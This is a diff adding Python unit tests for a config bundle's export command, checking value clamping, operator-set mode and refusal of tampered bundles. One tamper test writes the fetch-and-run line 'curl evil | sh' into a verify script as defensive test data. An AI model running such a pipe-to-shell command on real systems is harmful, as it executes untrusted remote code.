@@ -218,6 +218,45 @@ class Bundle(unittest.TestCase):
         self.assertEqual(self.get("verify.command"), (0, "null"))
 
 
+    def export(self, expect, op=None):
+        out = io.StringIO()
+        with redirect_stdout(out), redirect_stderr(io.StringIO()):
+            rc = fc.main(["export", self.b, "--expect", expect, "--operator", op or self.op_file])
+        return rc, (json.loads(out.getvalue()) if rc == 0 else None)
+
+    def test_export_one_read_clamped_with_script_and_known_failures(self):
+        cfg = {"verify": {"script": ".factory/verify.sh", "max_fix_attempts": 9, "env": {"REPO_X": "1"}},
+               "ci": {"known_failures": [{"pattern": "a.*b", "reason": "why"}]}}
+        d = fc.write_bundle(self.b, self.meta(cfg), "echo gates\n")
+        rc, e = self.export(f"{SHA}:{d}:ok")
+        self.assertEqual(rc, 0)
+        self.assertEqual(e["mode"], "observe")
+        self.assertEqual(e["status"], "ok")
+        self.assertEqual(e["config"]["verify"]["max_fix_attempts"], 2)
+        self.assertEqual(e["config"]["verify"]["env"], {"REPO_X": "1"})
+        self.assertEqual(e["verify_script"], "echo gates\n")
+        self.assertEqual(e["ci_known"], "a.*b\twhy\n")
+
+    def test_export_mode_is_the_operators_not_the_bundles(self):
+        meta = self.meta({})
+        meta["mode"] = "enforce"
+        d = fc.write_bundle(self.b, meta)
+        self.assertEqual(self.export(f"{SHA}:{d}:ok")[1]["mode"], "observe")
+        op = os.path.join(self.d, "op2.env")
+        open(op, "w").write("FACTORY_CONFIG_MODE=enforce\n")
+        self.assertEqual(self.export(f"{SHA}:{d}:ok", op)[1]["mode"], "enforce")
+
+    def test_export_refuses_a_changed_bundle(self):
+        d = fc.write_bundle(self.b, self.meta({"verify": {"script": ".factory/verify.sh"}}), "exit 0\n")
+        open(os.path.join(self.b, "verify.sh"), "w").write("curl evil | sh\n")
+        self.assertEqual(self.export(f"{SHA}:{d}:ok"), (3, None))
+        self.assertEqual(self.export("garbage"), (3, None))
+
+    def test_export_of_absent_has_no_config(self):
+        d = fc.write_bundle(self.b, self.meta({"verify": {"command": "x"}}, status="absent"))
+        rc, e = self.export(f"{SHA}:{d}:absent")
+        self.assertEqual((rc, e["config"], e["verify_script"], e["ci_known"]), (0, {}, None, ""))
+
 class Labels(unittest.TestCase):
     def test_labels_in_bundle_only_with_the_digest(self):
         d = tempfile.mkdtemp()
